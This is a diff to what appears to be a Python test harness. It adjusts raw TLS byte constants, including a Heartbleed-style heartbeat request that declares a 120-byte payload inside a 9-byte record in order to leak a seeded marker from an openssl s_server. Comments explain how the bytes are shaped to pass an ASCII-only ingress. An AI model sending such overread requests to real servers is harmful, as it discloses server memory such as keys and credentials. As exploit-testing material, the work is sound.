@@ -624,17 +624,24 @@ def transaction_images_p7(key):
 #     cannot contain the seeded marker.
 P4_TLS_APP_HDR = b"\x17\x03\x01"
 P4_SECRET_MARKER = b"sovereign-p4-secret-marker"
-# One record: app-data header + payload of marker plus filler (<=128B total).
-P4_SECRET_RECORD = (P4_TLS_APP_HDR + bytes([0x00, 0x6a]) + P4_SECRET_MARKER
-                    + b"A" * 90)
+# The ingress coerces the transaction body through String::from_utf8
+# (transport/src/ingress.rs), so every TLS byte must stay < 0x80: cipher
+# suite 0x002f (RSA AES128 SHA), zero extension list, ASCII random, and a
+# heartbeat payload of 0x78 (120) instead of the published 65535 -- the same
+# memcpy overrun (the copy always reads beyond the 9-byte record), at a
+# distance that keeps the whole differential inside the host's 128-byte
+# reply cap. The seed record plants the marker below both the 14-byte
+# heartbeat overwrite and inside the leak window.
+P4_SECRET_RECORD = (P4_TLS_APP_HDR + bytes([0x00, 0x6a])
+                    + b"A" * 60 + P4_SECRET_MARKER + b"A" * 20)
 P4_HB_TXN = (b"\x18\x03\x01" + b"\x00\x09"
-             + b"\x01" + b"\xff\xff" + b"uid" + b"P")
+             + b"\x01" + b"\x00\x78" + b"uid" + b"PPP")
 # Positive control (both legs answer this): a minimal ClientHello; the reply
 # starts with the handshake record type 0x16 0x03.
-P4_CLIENT_HELLO = (b"\x16\x03\x01\x00\x2e\x01\x00\x00\x2a\x03\x03"
-                   + bytes(range(32))
-                   + b"\x00\x00\x02\xc0\x2f\x01\x00"
-                   + b"\x00\x05\xff\x01\x00\x01\x00")
+P4_CLIENT_HELLO = (bytes([0x16, 0x03, 0x01, 0x00, 0x2f,
+                          0x01, 0x00, 0x00, 0x2b, 0x03, 0x01])
+                   + b"P4" * 16
+                   + bytes([0x00, 0x00, 0x02, 0x00, 0x2f, 0x01, 0x00, 0x00, 0x00]))
 P4_DAEMON_ON = (b"daemon-on "
                 b"/lib/ld-linux-x86-64.so.2 /bin/openssl s_server -accept 443 "
                 b"-cert /etc/p4-c.pem -key /etc/p4-k.pem -quiet")
